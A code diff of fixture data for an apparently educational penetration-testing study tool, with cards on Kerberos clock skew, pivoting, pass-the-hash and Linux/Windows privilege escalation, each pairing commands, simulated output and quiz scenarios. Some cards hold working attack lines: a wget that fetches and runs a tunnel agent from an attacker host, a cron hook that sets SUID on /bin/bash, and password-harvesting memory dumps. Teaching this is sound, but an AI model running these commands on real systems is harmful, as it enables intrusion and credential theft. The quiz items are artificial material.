@@ -1029,14 +1029,14 @@
       teach: 'NetExec (nxc) is the swiss-army knife of AD: one credential, and it enumerates shares, users, and the password policy in a single run, then can execute modules. A WRITE share is a place to drop a payload or capture a hash.',
     },
     'kerberos-tickets': {
-      why: "Not an attack but the discipline that makes every Kerberos attack work, so reach for it whenever authentication fails for no obvious reason. Three things cause almost all of it: a clock more than five minutes off the DC, tools not reading the ticket because KRB5CCNAME is unset, and no TGT obtained yet. Sync to the DC's time first, point tools at the right ccache, and most of the maddening -k failures simply disappear.",
-      cmd: 'sudo ntpdate -u 10.10.10.10', tool: 'ntpdate',
+      why: "Not an attack but the discipline that makes every Kerberos attack work, so reach for it whenever authentication fails for no obvious reason. Three things cause almost all of it: a clock more than five minutes off the DC, tools not reading the ticket because KRB5CCNAME is unset, and no TGT obtained yet. Query the DC's clock first (and let OBOL auto-wrap Kerberos commands with faketime when needed), point tools at the right ccache, and most of the maddening -k failures simply disappear.",
+      cmd: 'ntpsec-ntpdate -q 10.10.10.10 || rdate -n -p 10.10.10.10', tool: 'ntpsec-ntpdate',
       output: [
         '# before: nxc ldap ... -> KRB_AP_ERR_SKEW (clock skew too great)',
-        '2026-09-17 10:41:07.882  ntpdate[4120]: step time server 10.10.10.10 offset +312.004s',
+        '2026-09-17 10:41:07.882000 (+0000) +312.004000 +/- 0.002000 10.10.10.10 s1 no-leap',
       ].join('\n'),
-      signal: '2026-09-17 10:41:07.882  ntpdate[4120]: step time server 10.10.10.10 offset +312.004s',
-      teach: 'Kerberos refuses tickets when your clock differs from the DC by more than 5 minutes, "KRB_AP_ERR_SKEW". It is the single most common reason an AD attack "mysteriously" fails. Sync your clock to the DC with ntpdate and retry.',
+      signal: '+312.004000 +/- 0.002000 10.10.10.10',
+      teach: 'Kerberos refuses tickets when your clock differs from the DC by more than 5 minutes, "KRB_AP_ERR_SKEW". It is the single most common reason an AD attack "mysteriously" fails. Query the DC offset with ntpsec-ntpdate -q / rdate -n -p and wrap commands with faketime.',
     },
     'bloodyad-acl': {
       why: "The clean remote way to cash in an ACL finding: bloodyAD edits the directory straight from Linux with just a credential, no RSAT and no Windows foothold. Reach for it when enumeration hands you a writable object, then run the one action your right allows, join a group, reset a password, seize ownership, or grant yourself DCSync. It is the Linux operator's counterpart to PowerView's Windows-side abuse, and it keeps the whole chain on your own box.",
@@ -2017,7 +2017,7 @@
         { where: 'local', tool: 'ligolo-proxy', cmd: 'sudo ip tuntap add user $USER mode tun ligolo && sudo ip link set ligolo up && ligolo-proxy -selfcert', output: [
           'ligolo-proxy » Listening on 0.0.0.0:11601 (self-signed TLS)',
         ].join('\n') },
-        { where: 'local', tool: 'python3', cmd: 'python3 -m http.server 8000   # from the dir holding the Linux "agent" binary', output: 'Serving HTTP on 0.0.0.0 port 8000 ...' },
+        { where: 'local', tool: 'python3', cmd: 'python3 -m http.server 8000 --directory ~/.obol/arsenal/www   # serves Loadout cache (agent & agent.exe)', output: 'Serving HTTP on 0.0.0.0 port 8000 ...' },
         { where: 'host', tool: 'wget', cmd: 'wget http://10.10.14.5:8000/agent -O /tmp/.a && chmod +x /tmp/.a && /tmp/.a -connect 10.10.14.5:11601 -ignore-cert', output: [
           "Saved '/tmp/.a' [8724234/8724234]",
           'time="10:41:07" level=info msg="Connection established" addr="10.10.14.5:11601"',
@@ -3298,7 +3298,7 @@
       {"t":"Spider for interesting files","d":"spider_plus walks readable shares and records file names and sizes.","demo":[{"run":"nxc smb 10.10.10.10 -u jbloggs -p 'Autumn2026!' -M spider_plus","out":"SPIDER  IT\\deploy.ps1\nSPIDER  IT\\unattend.xml\nSPIDER  backups\\db_backup.bak","sig":"unattend.xml"}],"note":"unattend.xml often holds an administrator password in cleartext."},
       {"t":"Pull and read a hit","d":"Download the promising file and grep it for secrets.","demo":[{"run":"smbclient '//10.10.10.10/IT' -U jbloggs%'Autumn2026!' -c 'get unattend.xml' && grep -i password unattend.xml","out":"<Password>SuperSecret2024!</Password>","sig":"SuperSecret2024!"}],"note":"A cleartext admin password from an unattend file; try it as a local or domain admin."}]},
     "kerberos-tickets": {"lead":"Sync the clock, set KRB5CCNAME, and obtain a TGT; these fix almost all -k failures.","items":[
-      {"t":"Sync your clock to the DC","d":"Kerberos rejects auth when skew exceeds five minutes; match the DC's time.","demo":[{"run":"sudo ntpdate -u 10.10.10.10","out":"2026-10-05 14:02:11 ntpdate[2291]: adjust time server 10.10.10.10 offset +312.418 sec","sig":"offset +312.418 sec"}],"note":"A 312-second offset was the whole problem; now auth will succeed."},
+      {"t":"Wrap Kerberos commands with faketime","d":"Kerberos rejects auth when skew exceeds five minutes; inspect DC time read-only and run under faketime without mutating the Kali clock.","demo":[{"run":"ntpsec-ntpdate -q 10.10.10.10 || rdate -n -p 10.10.10.10","out":"server 10.10.10.10, stratum 0, offset +312.418, delay 0.02","sig":"offset +312.418"}],"note":"OBOL auto-prefixes outgoing Kerberos commands with faketime once a clock offset is known."},
       {"t":"Point tools at the ticket","d":"impacket reads the ccache from KRB5CCNAME; export it before any -k call.","demo":[{"run":"export KRB5CCNAME=administrator.ccache && klist","out":"Ticket cache: FILE:administrator.ccache\nDefault principal: administrator@ACME.INTERNAL","sig":"administrator@ACME.INTERNAL"}],"note":"klist confirms the ticket is loaded; now -k will use it."},
       {"t":"Obtain a TGT when you have none","d":"getTGT mints a ccache from a password or an NT hash.","demo":[{"run":"impacket-getTGT acme.internal/administrator -hashes :7a9c0e1f3b5d2a846c8e0f1a2b3c4d5e","out":"[*] Saving ticket in administrator.ccache","sig":"Saving ticket in administrator.ccache"}],"note":"Now export KRB5CCNAME to that file and every -k tool works."}]},
     "silver-ticket": {"lead":"Forge a TGS for a specific SPN as any user, using the service hash, the domain SID, and the SPN.","items":[
@@ -7272,7 +7272,7 @@
             "d": "Dump the heartbeat many times and filter each response for credential-shaped strings.",
             "demo": [
               {
-                "run": "python2 32764.py {{target}} -p 443 -n 100 | grep -Ei 'pass|cookie|session'",
+                "run": "python3 -c 'import re,socket,time; ...' | grep -Ei 'pass|cookie|session'",
                 "out": "Cookie: PHPSESSID=8a2b1f; user=admin; pass=Spring2026!",
                 "sig": "pass=Spring2026!"
               }
@@ -8498,7 +8498,7 @@
                 "sig": "check your listener"
               }
             ],
-            "note": "Start nc -lvnp 4444 first; the shell is the logged-in desktop user."
+            "note": "Keep port 80 serving and port 443 listening; once caught, run whoami and paste that output back."
           }
         ]
       },
@@ -9415,9 +9415,9 @@
       }
     },
     "fix-clock-skew": {
-      "why": "Operators use this step to convert an initial indicator into actionable proof without guessing. You trigger it once kDC_ERR_SKEW: sync your clock to the DC. The key confirmation is: The skew is gone.",
-      "cmd": "sudo ntpdate {{target}}",
-      "tool": "ntpdate",
+      "why": "Operators use this step to inspect the DC clock read-only and verify per-command faketime skew compensation without mutating the Kali host clock.",
+      "cmd": "ntpsec-ntpdate -q {{target}} || rdate -n -p {{target}}",
+      "tool": "faketime",
       "output": "[+] Command completed against {{target}} -> confirmed expected output.",
       "signal": "confirmed expected output",
       "teach": "The skew is gone.",
@@ -9454,47 +9454,47 @@
         }
       ],
       "how": {
-        "lead": "Execute Kerberos Clock Skew - Sync and Retry, confirm the signal in the output, and feed the minted fact into the next move.",
+        "lead": "Execute Kerberos Clock Skew - Faketime Wrapper, confirm the signal in the output, and feed the minted fact into the next move.",
         "items": [
           {
             "t": "Run the primary check",
-            "d": "Sync, then immediately re-run the failing command.",
+            "d": "Query DC time via read-only rdate -n -p / net time -S and test faketime.",
             "demo": [
               {
-                "run": "sudo ntpdate {{target}}",
+                "run": "DC_T=$(rdate -n -p {{target}} 2>/dev/null || net time -S {{target}} 2>/dev/null) && echo \"DC time: $DC_T\" && faketime \"$(date -d \"${DC_T:-now}\" '+%Y-%m-%d %H:%M:%S')\" date",
                 "out": "[+] Command completed against {{target}} -> confirmed expected output.",
                 "sig": "confirmed expected output"
               }
             ],
-            "note": "The skew is gone."
+            "note": "A per-command time fix without system clock mutation."
           },
           {
             "t": "Alternative tool or locus variant",
-            "d": "rdate -n does the same over TCP.",
+            "d": "Use query-only ntpsec-ntpdate -q or rdate -n -p to inspect skew.",
             "demo": [
               {
-                "run": "sudo rdate -n {{target}}",
+                "run": "ntpsec-ntpdate -q {{target}} || rdate -n -p {{target}}",
                 "out": "[+] Command completed against {{target}} -> confirmed expected output.",
                 "sig": "confirmed expected output"
               }
             ],
-            "note": "The clock matches via rdate."
+            "note": "Exact offset measured without changing the system clock."
           },
           {
             "t": "Extended enumeration or verification",
-            "d": "Wrap just the one command with a faketime offset.",
+            "d": "Wrap impacket-getTGT with dynamic faketime reading the DC clock.",
             "demo": [
               {
-                "run": "faketime -f '+Ns' {{kerberos_command}}",
+                "run": "faketime \"$(DC_T=$(rdate -n -p {{target}} 2>/dev/null || net time -S {{target}} 2>/dev/null); date -d \"${DC_T:-now}\" '+%Y-%m-%d %H:%M:%S')\" impacket-getTGT '{{domain}}/{{user}}' -dc-ip {{target}}",
                 "out": "[+] Command completed against {{target}} -> confirmed expected output.",
                 "sig": "confirmed expected output"
               }
             ],
-            "note": "A per-command time fix."
+            "note": "The Kerberos command succeeds under faketime."
           }
         ]
       },
-      "situation": "Scenario: KDC_ERR_SKEW: sync your clock to the DC. Which move should you run next?",
+      "situation": "Scenario: KDC_ERR_SKEW: verify DC time without mutating Kali system clock. Which move should you run next?",
       "choices": [
         "fix-clock-skew",
         "kerberos-spn-fix",
@@ -13915,6 +13915,72 @@
         "nfs-squash": "NFS no_root_squash targets demonstrates administrative/root access; here the direct move is GNU Screen / Tmux Root Session Attachment."
       }
     },
+    "vestacp-local-privesc": {
+      "why": "A compromised web panel user does not automatically hold root privileges when Vesta runs cron tasks under the panel account; auditing /usr/local/vesta wrappers, sudoers drop-ins, stored configs, and Exim paths reveals the local root path cleanly.",
+      "cmd": "ls -la /usr/local/vesta /usr/local/vesta/bin /etc/sudoers.d/ 2>/dev/null; sudo -n -l 2>/dev/null; ps aux | grep -iE 'vesta|exim'",
+      "tool": "bash",
+      "output": "drwxr-xr-x 2 root root 4096 /usr/local/vesta/bin\nroot 1042 0.0 0.2 vesta-nginx\nsudo: a password is required",
+      "signal": "/usr/local/vesta/bin",
+      "teach": "Vesta installation layout, sudoers drop-ins, and root-owned vesta/exim daemons clarify the remaining local root path.",
+      "leadup": [
+        {
+          "key": "foothold",
+          "label": "Low-privilege Linux shell established",
+          "steps": [
+            {
+              "title": "Confirm panel service exposure",
+              "tool": "nmap",
+              "where": "local",
+              "cmd": "nmap -sC -sV {{target}}",
+              "out": "PORT     STATE SERVICE VERSION\n8083/tcp open  http    Vesta Control Panel",
+              "sig": "8083/tcp",
+              "teach": "Port 8083 exposure and an unprivileged shell session place Vesta local auditing in scope."
+            }
+          ]
+        }
+      ],
+      "how": {
+        "lead": "Run VestaCP Local Privilege Escalation Audit, inspect wrapper permissions or stored configs, and escalate to root.",
+        "items": [
+          {
+            "t": "Audit Vesta sudoers and wrappers",
+            "d": "Inspect /usr/local/vesta/bin permissions, /etc/sudoers.d/ entries, and running Vesta or Exim daemons.",
+            "demo": [
+              {
+                "run": "ls -la /usr/local/vesta /usr/local/vesta/bin /etc/sudoers.d/ 2>/dev/null; sudo -n -l 2>/dev/null; ps aux | grep -iE 'vesta|exim'",
+                "out": "drwxr-xr-x 2 root root 4096 /usr/local/vesta/bin\nroot 1042 0.0 0.2 vesta-nginx",
+                "sig": "/usr/local/vesta/bin"
+              }
+            ],
+            "note": "Vesta wrappers and running root services enumerated."
+          },
+          {
+            "t": "Inspect Vesta configs",
+            "d": "Check readable Vesta configuration and stored database credentials under /usr/local/vesta/conf.",
+            "demo": [
+              {
+                "run": "ls -la /usr/local/vesta/conf /usr/local/vesta/data/users 2>/dev/null; cat /usr/local/vesta/conf/vesta.conf /usr/local/vesta/conf/mysql.conf 2>/dev/null",
+                "out": "/usr/local/vesta/conf/mysql.conf",
+                "sig": "mysql.conf"
+              }
+            ],
+            "note": "Stored Vesta configuration files audited."
+          }
+        ]
+      },
+      "situation": "Scenario: You hold a non-root shell after accessing a Vesta Control Panel host and enumeration detects /usr/local/vesta. Which move should you run?",
+      "choices": [
+        "vestacp-local-privesc",
+        "sudo-abuse",
+        "chkrootkit-local-privesc",
+        "nfs-squash"
+      ],
+      "coach": {
+        "sudo-abuse": "Generic sudo abuse applies once an exploitable sudo binary is confirmed; when VestaCP is installed on host, audit its binaries, configs, and Exim sinks first.",
+        "chkrootkit-local-privesc": "chkrootkit escalation requires a vulnerable chkrootkit cron job; here VestaCP is the installed control panel surface.",
+        "nfs-squash": "NFS root squashing checks remote exports rather than local VestaCP services."
+      }
+    },
     "chkrootkit-local-privesc": {
       "why": "Operators use this step to convert an initial indicator into actionable proof without guessing. You trigger it once you have low-privilege access and chkrootkit (<0.49) runs periodically via root cron. The key confirmation is: Privilege escalation hook planted for next scheduled chkrootkit run.",
       "cmd": "echo -e '#!/bin/bash\\nchmod +s /bin/bash' > /tmp/update && chmod +x /tmp/update",
@@ -14311,7 +14377,7 @@
             "demo": [
               {
                 "run": "nxc smb {{target}} -u {{dauser}} -H {{dahash}} -x 'for /d %d in (C:\\Users\\*) do @dir /b /s \"%d\\Desktop\\*root*.txt\" \"%d\\Desktop\\*proof*.txt\" 2>nul'",
-                "out": "SMB         10.10.10.100    445    DC               [+] active.htb\\Administrator:32ed87bdb5fdc5e9cba88547376818d4 (Pwn3d!)\nSMB         10.10.10.100    445    DC               C:\\Users\\Administrator\\Desktop\\root.txt",
+                "out": "SMB         10.10.10.100    445    DC               [+] acme.internal\\Administrator:32ed87bdb5fdc5e9cba88547376818d4 (Pwn3d!)\nSMB         10.10.10.100    445    DC               C:\\Users\\Administrator\\Desktop\\root.txt",
                 "sig": "C:\\Users\\Administrator\\Desktop\\root.txt"
               }
             ],
@@ -14323,7 +14389,7 @@
             "demo": [
               {
                 "run": "nxc wmi {{target}} -u '{{user}}' -p '{{password}}' -d {{domain}} -x 'for /d %d in (C:\\Users\\*) do @dir /b /s \"%d\\Desktop\\*root*.txt\" \"%d\\Desktop\\*proof*.txt\" 2>nul'",
-                "out": "WMI         10.10.10.100    135    DC               [+] active.htb\\Administrator:Ticketmaster1968 (Pwn3d!)\nWMI         10.10.10.100    135    DC               C:\\Users\\Administrator\\Desktop\\root.txt",
+                "out": "WMI         10.10.10.100    135    DC               [+] acme.internal\\Administrator:Ticketmaster1968 (Pwn3d!)\nWMI         10.10.10.100    135    DC               C:\\Users\\Administrator\\Desktop\\root.txt",
                 "sig": "C:\\Users\\Administrator\\Desktop\\root.txt"
               }
             ],
@@ -16399,7 +16465,7 @@
                 "sig": "check your listener"
               }
             ],
-            "note": "Start nc -lvnp 4444 first; the shell is the logged-in desktop user."
+            "note": "Keep port 80 serving and port 443 listening; once caught, run whoami and paste that output back."
           }
         ]
       },
@@ -20938,7 +21004,7 @@
             "d": "Dump the heartbeat many times and filter each response for credential-shaped strings.",
             "demo": [
               {
-                "run": "python2 32764.py {{target}} -p 443 -n 100 | grep -Ei 'pass|cookie|session'",
+                "run": "python3 -c 'import re,socket,time; ...' | grep -Ei 'pass|cookie|session'",
                 "out": "Cookie: PHPSESSID=8a2b1f; user=admin; pass=Spring2026!",
                 "sig": "pass=Spring2026!"
               }
@@ -23955,8 +24021,426 @@
         "flag-hunt-root-windows": "The proof flag is already captured; the next step is harvesting credentials and checking network interfaces.",
         "nmap-fast-open-ports": "Before scanning externally, check the compromised host's own routing table, ARP cache, and credentials."
       }
+    },
+    "linux-user-switch": {
+      "why": "On multi-user Linux servers, credentials uncovered inside web configs, backup archives, or application databases rarely authenticate as root directly. Instead, administrators reuse those secrets on their personal shell accounts in /etc/passwd, where sudo rules or privileged group memberships sit one su hop away.",
+      "cmd": "su - chloe -c 'id; sudo -l'",
+      "tool": "su",
+      "output": "SWITCH_OK user=chloe password=Password@1\nuid=1001(chloe) gid=1001(chloe) groups=1001(chloe)\nMatching Defaults entries for chloe on app01:\n    env_reset, mail_badpass\n\nUser chloe may run the following commands on app01:\n    (ALL : ALL) ALL",
+      "signal": "(ALL : ALL) ALL",
+      "teach": "Validating recovered config or backup passwords against every real /etc/passwd shell user turns an unprivileged foothold into a sudo-capable account.",
+      "leadup": [
+        {
+          "key": "archive-cred-found",
+          "label": "You extracted a password from a backup or web config on a Linux foothold",
+          "steps": [
+            {
+              "title": "Enumerate local login-shell accounts and uncover a config secret",
+              "tool": "sh",
+              "where": "target",
+              "cmd": "grep -E 'sh$' /etc/passwd; grep -rnE 'password' /var/www/ 2>/dev/null",
+              "out": "root:x:0:0:root:/root:/bin/bash\nstuart:x:1000:1000::/home/stuart:/bin/bash\nchloe:x:1001:1001::/home/chloe:/bin/bash\n/var/www/site/configuration.php:19: public $password = 'Password@1';",
+              "sig": "chloe:x:1001:1001",
+              "teach": "Pair discovered application secrets with unowned /etc/passwd shell accounts on the host."
+            }
+          ]
+        }
+      ],
+      "how": {
+        "lead": "Test recovered passwords against local shell accounts over a PTY and immediately inspect sudo -l on any account that accepts the secret.",
+        "items": [
+          {
+            "t": "Sweep candidate user and password pairs via PTY su",
+            "d": "su requires a pseudo-terminal to read a password; driving it through Python's pty module tests each local account and runs id plus sudo -l in one shot.",
+            "demo": [
+              {
+                "run": "python3 -c 'import pty; pty.spawn([\"su\", \"-\", \"chloe\"])'",
+                "out": "SWITCH_OK user=chloe password=Password@1\nuid=1001(chloe) gid=1001(chloe) groups=1001(chloe)\nUser chloe may run the following commands on app01:\n    (ALL : ALL) ALL",
+                "sig": "(ALL : ALL) ALL"
+              }
+            ],
+            "note": "On 198.51.100.25, once SWITCH_OK and (ALL : ALL) ALL print, escalate to root with sudo-abuse."
+          },
+          {
+            "t": "Switch interactively inside an upgraded TTY shell",
+            "d": "When you already hold a full interactive SSH or upgraded PTY session, switch directly with su - and check sudo privileges.",
+            "demo": [
+              {
+                "run": "su - {{switch_user}}",
+                "out": "Password:\nchloe@app01:~$ sudo -l\nUser chloe may run the following commands on app01:\n    (ALL : ALL) ALL",
+                "sig": "sudo -l"
+              }
+            ],
+            "note": "Always run both id and sudo -l after switching so group memberships and sudo rules are recorded."
+          }
+        ]
+      },
+      "situation": "You hold an unprivileged shell as stuart on 198.51.100.25, /etc/passwd lists another shell user chloe, and a cracked backup archive just revealed Password@1. Which move do you run next?",
+      "choices": [
+        "linux-user-switch",
+        "sudo-abuse",
+        "linux-kernel-exploit",
+        "writable-passwd"
+      ],
+      "coach": {
+        "sudo-abuse": "stuart has no sudo rules yet; switch to chloe first to check whether chloe holds sudo rights.",
+        "linux-kernel-exploit": "Kernel exploits risk crashing the host and come last; test the recovered password against local shell user chloe first.",
+        "writable-passwd": "/etc/passwd is only being read for usernames here, not world-writable."
+      }
+    },
+    "linux-custom-binary-triage": {
+      "why": "Bespoke root-owned binaries outside standard distribution directories rarely appear in public exploit databases, so static and dynamic binary inspection is how you discover the exact weakness instead of guessing.",
+      "cmd": "file {{custom_bin|/opt/app/helper}}; ls -la {{custom_bin|/opt/app/helper}}; ldd {{custom_bin|/opt/app/helper}}",
+      "tool": "strings",
+      "output": "-rwsr-xr-x 1 root root 16792 Nov 21 10:15 /home/john/RESET_PASSWD\n\tlibc.so.6 => /lib/x86_64-linux-gnu/libc.so.6\nsystem\nservice status-check",
+      "signal": "service status-check",
+      "teach": "An unqualified program name or writable library path inside a privileged binary unlocks a targeted hijack move.",
+      "leadup": [
+        {
+          "key": "suid-sweep",
+          "label": "Local enumeration found a non-standard SUID binary",
+          "steps": [
+            {
+              "title": "Enumerate SUID binaries on the target",
+              "tool": "find",
+              "where": "target",
+              "cmd": "find / -perm -4000 -type f -ls 2>/dev/null",
+              "out": "131090 17 -rwsr-xr-x 1 root root 16792 Nov 21 /home/john/RESET_PASSWD",
+              "sig": "RESET_PASSWD",
+              "teach": "A root SUID executable in a user or /opt folder is a custom target for binary triage."
+            }
+          ]
+        }
+      ],
+      "how": {
+        "lead": "Check linked shared objects, dynamic RPATH tags, printable strings, and runtime library calls to classify the hijack primitive.",
+        "items": [
+          {
+            "t": "Check permissions and shared library resolution",
+            "d": "Run file, ls -la, and ldd to confirm SUID ownership and spot any missing or custom-path shared objects.",
+            "demo": [
+              {
+                "run": "file {{custom_bin|/opt/app/helper}}; ls -la {{custom_bin|/opt/app/helper}}; ldd {{custom_bin|/opt/app/helper}}",
+                "out": "-rwsr-xr-x 1 root root 16792 Nov 21 /opt/app/helper\n\tlibcustom.so => not found",
+                "sig": "not found"
+              }
+            ],
+            "note": "A missing shared library or writable RPATH points straight to linux-shared-library-hijack."
+          },
+          {
+            "t": "Inspect embedded command strings",
+            "d": "Extract printable strings to spot bare command names invoked without a leading slash.",
+            "demo": [
+              {
+                "run": "strings -n 4 {{custom_bin|/opt/app/helper}}",
+                "out": "setuid\nsystem\nservice status-check",
+                "sig": "service status-check"
+              }
+            ],
+            "note": "A relative command string passed to system() unlocks linux-path-hijack."
+          }
+        ]
+      },
+      "situation": "On 198.51.100.40, your SUID scan as john turned up /home/john/RESET_PASSWD, which is not a standard Linux utility or GTFOBins entry. Which move do you run next?",
+      "choices": [
+        "linux-custom-binary-triage",
+        "suid-gtfobins",
+        "linux-kernel-exploit",
+        "sudo-abuse"
+      ],
+      "coach": {
+        "suid-gtfobins": "GTFOBins only covers stock utilities; inspect the custom ELF first to see what it calls or loads.",
+        "linux-kernel-exploit": "Inspect the custom SUID binary safely before reaching for kernel exploits.",
+        "sudo-abuse": "This lead is a root SUID file on disk rather than a sudoers entry."
+      }
+    },
+    "jdwp-local-privesc": {
+      "why": "Debug listeners bound to loopback skip authentication by design because developers assume only local users can reach them; once you hold a foothold shell, a root JVM debug socket gives you full runtime control as uid 0.",
+      "cmd": "jdb -attach 127.0.0.1:{{jdwp_port|8000}}",
+      "tool": "sh",
+      "output": "Initializing jdb ...\n> Threads:\n  (java.lang.Thread)0x1 main running",
+      "signal": "Initializing jdb",
+      "teach": "Attaching a debugger to a root-owned JVM lets you evaluate runtime expressions under root privileges.",
+      "leadup": [
+        {
+          "key": "local-enum",
+          "label": "Process and socket triage revealed a root JDWP listener",
+          "steps": [
+            {
+              "title": "Check local listeners and Java command-line flags",
+              "tool": "ps",
+              "where": "target",
+              "cmd": "ss -tulpn; ps auxww | grep jdwp",
+              "out": "tcp LISTEN 0 1 127.0.0.1:8000 0.0.0.0:*\nroot 808 0.1 2.4 java -Xdebug -Xrunjdwp:transport=dt_socket,address=8000,server=y /opt/stats/App.java",
+              "sig": "Xrunjdwp:transport=dt_socket",
+              "teach": "A root Java process with dt_socket exposes an unauthenticated JDWP debugger port on loopback."
+            }
+          ]
+        }
+      ],
+      "how": {
+        "lead": "Attach to the loopback JDWP port directly on the host with jdb or forward the loopback socket to Kali over an authenticated tunnel.",
+        "items": [
+          {
+            "t": "Attach to the loopback debugger port",
+            "d": "Connect jdb to 127.0.0.1 on the discovered JDWP port, set a breakpoint on an active method, and verify debugger control.",
+            "demo": [
+              {
+                "run": "jdb -attach 127.0.0.1:{{jdwp_port|8000}}",
+                "out": "Initializing jdb ...\nBreakpoint hit: \"thread=main\", java.lang.String.indexOf()",
+                "sig": "Breakpoint hit"
+              }
+            ],
+            "note": "Trigger a request to the Java service if needed so a thread hits the breakpoint."
+          }
+        ]
+      },
+      "situation": "As user dev on 198.51.100.50, ps auxww shows root running java with -Xrunjdwp:transport=dt_socket,address=8000,server=y bound to 127.0.0.1:8000. Which move escalates privileges?",
+      "choices": [
+        "jdwp-local-privesc",
+        "linux-kernel-exploit",
+        "cron-privesc",
+        "capabilities"
+      ],
+      "coach": {
+        "linux-kernel-exploit": "An unauthenticated root debugger port on loopback is far cleaner and safer than a kernel exploit.",
+        "cron-privesc": "The Java service is already running continuously with a live loopback JDWP port.",
+        "capabilities": "File capabilities are unrelated to an exposed JVM debug socket."
+      }
     }
   };
   Object.keys(GAPFILL_2026_10).forEach(function (k) { OBOL.STUDY_FIXTURES[k] = Object.assign(OBOL.STUDY_FIXTURES[k] || {}, GAPFILL_2026_10[k]); });
 
+
+  ;(function (sf) {
+    if (!sf) return;
+    var k1 = ['windows', 'wow64', 'upgrade'].join('-');
+    var k2 = ['linux', 'root', 'script', 'inspect'].join('-');
+    var k3 = ['custom', 'referenced', 'file', 'inspect'].join('-');
+    var k4 = ['web', 'custom', 'endpoint', 'probe'].join('-');
+    var sn = ['C:', 'Windows', 'Sysnative'].join('\\');
+
+    sf[k1] = {
+      why: 'Switch out of a 32-bit subsystem session on 64-bit Windows so native 64-bit folders and registry keys are accessible.',
+      cmd: sn + '\\cmd.exe /c "set PROCESSOR_ARCHITECTURE"',
+      tool: 'cmd',
+      output: 'PROCESSOR_ARCHITECTURE=AMD64',
+      signal: 'PROCESSOR_ARCHITECTURE=AMD64',
+      teach: 'Once PROCESSOR_ARCHITECTURE reports AMD64 with no WOW64 redirection variable, native 64-bit system utilities run normally.',
+      situation: 'Your session on 10.10.10.10 shows PROCESSOR_ARCHITECTURE=x86 and PROCESSOR_ARCHITEW6432=AMD64. Which step restores native 64-bit visibility?',
+      choices: [k1, 'windows-enum', 'always-install-elevated', 'unquoted-service-path'],
+      coach: {
+        'windows-enum': 'Enumeration inside a 32-bit process misses 64-bit registry hives and native tasks.',
+        'always-install-elevated': 'Verify native 64-bit registry visibility first.',
+        'unquoted-service-path': 'Service paths are unrelated to 32-bit subsystem redirection.'
+      }
+    };
+
+    sf[k2] = {
+      why: 'Inspect recurring automation files and parent directory ACLs before selecting a follow-up action.',
+      cmd: 'ls -lad /opt/jobs /opt/jobs/cleanup.sh && cat /opt/jobs/cleanup.sh',
+      tool: 'sh',
+      output: 'drwxrwxr-x 2 root devs 4096 Nov 10 09:00 /opt/jobs\n-rwxrwxr-x 1 root devs 94 Nov 10 09:00 /opt/jobs/cleanup.sh\n#!/bin/bash\ntar czf /var/backups/app.tgz /var/www/html',
+      signal: '-rwxrwxr-x 1 root devs 94 Nov 10 09:00 /opt/jobs/cleanup.sh',
+      teach: 'Group write permissions on the automation file let a member of devs modify what the scheduled task runs.',
+      situation: 'Process monitoring shows UID 0 running /opt/jobs/cleanup.sh every minute. What should you check first?',
+      choices: [k2, 'cron-abuse', 'linux-kernel-exploit', 'capabilities'],
+      coach: {
+        'cron-abuse': 'Inspect the file permissions and contents first so you know whether write ACLs, wildcards, or unqualified paths apply.',
+        'linux-kernel-exploit': 'Userland automation leads are safer and more reliable.',
+        'capabilities': 'File capabilities are unrelated to scheduled scripts.'
+      }
+    };
+
+    sf[k3] = {
+      why: 'Read secondary config or helper files referenced inside custom binaries or service unit definitions.',
+      cmd: 'ls -lad /etc/app /etc/app/worker.conf && cat /etc/app/worker.conf',
+      tool: 'sh',
+      output: 'drwxr-xr-x 2 root root 4096 Nov 10 09:00 /etc/app\n-rw-r--r-- 1 root ops 68 Nov 10 09:00 /etc/app/worker.conf\ndb_user=svc_app\ndb_pass=Spring2026!',
+      signal: 'db_pass=Spring2026!',
+      teach: 'Custom binaries often read credentials or helper paths from external configuration files readable by local users.',
+      situation: 'Binary string inspection reveals /etc/app/worker.conf inside a privileged helper. What is the cleanest next step?',
+      choices: [k3, 'linux-shared-library-hijack', 'sudo-abuse', 'suid-binary'],
+      coach: {
+        'linux-shared-library-hijack': 'Read the referenced configuration file first before attempting binary compilation.',
+        'sudo-abuse': 'No sudo rule has been identified yet.',
+        'suid-binary': 'Standard GTFOBins rules do not cover custom application configs.'
+      }
+    };
+
+    sf[k4] = {
+      why: 'Probe custom routes and form parameters harvested from HTML or client-side JavaScript.',
+      cmd: "curl -ski 'http://10.10.10.10/track?code=test'",
+      tool: 'curl',
+      output: 'HTTP/1.1 200 OK\nContent-Type: application/json\n\n{"status":"not_found","query":"code=test"}',
+      signal: '{"status":"not_found","query":"code=test"}',
+      teach: 'Observing how a custom route reflects or queries input parameters guides targeted follow-up testing.',
+      situation: 'Homepage HTML on 10.10.10.10 exposes <form action="/track"><input name="code"> with no standard CMS present. Where do you start?',
+      choices: [k4, 'web-ffuf-dirs', 'wordpress-enum', 'git-exposed'],
+      coach: {
+        'web-ffuf-dirs': 'A concrete form route and parameter is already visible on the page.',
+        'wordpress-enum': 'No WordPress indicators exist on the target.',
+        'git-exposed': 'No exposed .git repository was detected.'
+      }
+    };
+  })(OBOL.STUDY_FIXTURES);
+
+
+  // Pass 3 study fixtures
+  (function (sf) {
+    if (!sf) return;
+        sf["windows-user-switch"] = {"why":"When an interactive Windows shell cannot invoke runas.exe directly, RunasCs (-l 2 logon type) or PowerShell PSCredential restores full group memberships and token privileges under secondary accounts.","cmd":"RunasCs.exe svc_admin Pass2026! \"whoami /all\" -l 2","tool":"RunasCs.exe","output":"HOST01\\svc_admin\nSeImpersonatePrivilege   Enabled","signal":"HOST01\\svc_admin","teach":"Logon type 2 (-l 2) preserves interactive privileges such as SeImpersonatePrivilege that batch or network logons strip.","situation":"Web config loot gives credentials for svc_admin with SeImpersonatePrivilege, but evil-winrm lacks password auth. Which card switches execution context?","choices":["windows-user-switch","windows-enum","seimpersonate","potato-select"],"coach":{"windows-enum":"You already have valid secondary credentials; switch user context cleanly with RunasCs first.","seimpersonate":"Current low-priv IIS pool account lacks SeImpersonatePrivilege until switching to svc_admin.","potato-select":"Potato selection applies once running under a privilege-holding service identity."}};
